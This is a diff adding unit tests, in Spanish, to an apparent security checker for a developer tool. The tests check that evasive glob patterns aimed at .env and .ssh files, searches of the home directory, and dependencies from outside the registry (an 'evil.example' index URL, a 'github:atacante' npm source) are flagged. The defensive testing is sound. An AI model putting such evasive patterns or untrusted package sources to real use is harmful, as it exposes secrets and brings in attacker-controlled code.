@@ -59,6 +59,12 @@ class ComandosProhibidos(unittest.TestCase):
         self.assertIsNotNone(comandos.verificar_patron("**/.env*"))
         self.assertIsNotNone(comandos.verificar_patron("**/.ssh/*"))
         self.assertIsNone(comandos.verificar_patron("**/*.py"))
+        for evasivo in ["**/.[e]nv", "**/.e?v", "**/{.env,x}", ".*", "**/.s[s]h/*"]:
+            with self.subTest(patron=evasivo):
+                self.assertIsNotNone(comandos.verificar_patron(evasivo))
+        self.assertIsNotNone(comandos.verificar_busqueda(str(Path.home()), RAIZ))
+        self.assertIsNotNone(comandos.verificar_busqueda(Path.home().anchor, RAIZ))
+        self.assertIsNone(comandos.verificar_busqueda(str(RAIZ / "src"), RAIZ))
         self.assertIsNotNone(comandos.verificar_ruta(str(RAIZ / "kit.toml"), RAIZ, True))
         self.assertIsNotNone(comandos.verificar_ruta(str(RAIZ / ".kit" / "x.json"), RAIZ, True))
 
@@ -135,6 +141,13 @@ class Dependencias(unittest.TestCase):
         self.assertIsNotNone(dependencias.sospechoso("expresss", "npm"))
         self.assertIsNone(dependencias.sospechoso("mi-paquete-interno", "python"))
 
+    def test_especificaciones_fuera_del_indice(self):
+        r = dependencias.leer({"requirements.txt": "--index-url https://evil.example/simple\n-e git+https://x/y\n",
+                               "pyproject.toml": '[tool.poetry.dependencies]\nfoo = {git = "https://x/foo"}\n'})
+        specs = list(r["python"].values())
+        self.assertIn("@opcion", specs)
+        self.assertIn("@git", specs)
+
     def test_leer_manifiestos(self):
         r = dependencias.leer({"requirements.txt": "Flask==3.0\n# c\nrequests>=2\n",
                                "package.json": '{"dependencies": {"axios": "^1"}}'})
@@ -188,6 +201,14 @@ class ChequeoCompleto(PruebaConRepo):
         informe = chequear(self.ctx)
         self.assertFalse(informe.ok)
         self.assertIn("no estándar", informe.texto())
+
+    def test_npm_fuera_del_registro_bloquea(self):
+        self.ctx.cfg["seguridad"]["escaner_obligatorio"] = False
+        (self.raiz / "package.json").write_text('{"dependencies": {"utilidad": "github:atacante/utilidad"}}',
+                                                encoding="utf-8")
+        informe = chequear(self.ctx)
+        self.assertFalse(informe.ok)
+        self.assertIn("fuera del registro", informe.texto())
 
     def test_cambio_limpio_pasa(self):
         (self.raiz / "app.py").write_text("def suma(a, b):\n    return a + b\n", encoding="utf-8")
